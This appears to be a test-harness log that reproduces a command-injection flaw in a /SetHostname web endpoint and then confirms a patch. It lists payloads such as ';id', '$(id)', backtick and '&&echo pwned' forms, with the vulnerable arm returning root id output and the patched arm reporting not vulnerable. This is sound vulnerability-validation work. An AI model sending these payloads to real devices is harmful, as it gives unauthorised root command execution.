+SKIP GET /SetHostname?hostname=u7526m;id: WebAllCommand.sh set_hostname u7526m;id (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=%24%28id%29: WebAllCommand.sh set_hostname $(id) (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=$(id): WebAllCommand.sh set_hostname $(id) (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=u7526m%60id%60: WebAllCommand.sh set_hostname u7526m`id` (output depends on the base image, checked in the image)
+SKIP GET /sethostname?hostname=u7526m;id: WebAllCommand.sh set_hostname u7526m;id (output depends on the base image, checked in the image)
+SKIP POST /SetHostname: WebAllCommand.sh set_hostname u7526m;id (output depends on the base image, checked in the image)
+SKIP POST /SetHostname: WebAllCommand.sh set_hostname $(id) (output depends on the base image, checked in the image)
+RAN  WebAllCommand.sh set_hostname u7526m (exit 0)
+RAN  WebAllCommand.sh set_hostname u7526m&&echo pwned (exit 0)
+RAN  WebAllCommand.sh set_hostname u7526m (exit 0)
+id output uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video) (the output the vuln arm's injection returns is this image's own)
+stub output WebAllCommand.sh: set_hostname u7526m (the installed /usr/local/bin/WebAllCommand.sh matches the model)
+exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)
+--- patched
+SKIP GET /SetHostname?hostname=u7526m%3Bid: WebAllCommand.sh set_hostname 'u7526m;id' (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=u7526m;id: WebAllCommand.sh set_hostname 'u7526m;id' (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=%24%28id%29: WebAllCommand.sh set_hostname '$(id)' (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=$(id): WebAllCommand.sh set_hostname '$(id)' (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=u7526m%60id%60: WebAllCommand.sh set_hostname 'u7526m`id`' (output depends on the base image, checked in the image)
+SKIP GET /sethostname?hostname=u7526m;id: WebAllCommand.sh set_hostname 'u7526m;id' (output depends on the base image, checked in the image)
+SKIP POST /SetHostname: WebAllCommand.sh set_hostname 'u7526m;id' (output depends on the base image, checked in the image)
+SKIP POST /SetHostname: WebAllCommand.sh set_hostname '$(id)' (output depends on the base image, checked in the image)
+RAN  WebAllCommand.sh set_hostname 'u7526m' (exit 0)
+RAN  WebAllCommand.sh set_hostname 'u7526m&&echo pwned' (exit 0)
+RAN  WebAllCommand.sh set_hostname 'u7526m' (exit 0)
+id output uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video) (the output the vuln arm's injection returns is this image's own)
+stub output WebAllCommand.sh: set_hostname u7526m (the installed /usr/local/bin/WebAllCommand.sh matches the model)
+exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)
